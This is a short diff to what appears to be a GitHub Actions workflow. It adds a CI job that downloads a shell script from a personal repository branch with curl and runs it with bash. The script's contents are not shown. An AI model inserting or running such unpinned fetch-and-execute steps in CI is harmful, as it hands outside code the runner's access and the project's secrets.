@@ -14,6 +14,7 @@ jobs:
         include:
           - { name: "ide, cloning a project: all tests, clippy, format", os: ubuntu-24.04, commit: "85bbcecbad538d9fd9574a97133eed4d352d4081", folder: ide, run: "red=0; lint || red=1; cargo fmt --all -- --check || red=1; cargo test --locked --no-fail-fast || red=1; [ $red = 0 ]" }
           - { name: "ide, cloning a project: through a real engine", os: ubuntu-24.04, commit: "85bbcecbad538d9fd9574a97133eed4d352d4081", folder: ide, run: "e2e worktree_create repository_clone repository_create" }
+          - { name: "what reads the root permissions", os: ubuntu-24.04, commit: "85bbcecbad538d9fd9574a97133eed4d352d4081", folder: ".", run: "curl -fsSL --retry 6 --retry-all-errors -o $RUNNER_TEMP/policy.sh https://raw.githubusercontent.com/JustYannicc/workers/proof-tools/policy.sh && bash $RUNNER_TEMP/policy.sh" }
     runs-on: ${{ matrix.os }}
     timeout-minutes: 75
     env:
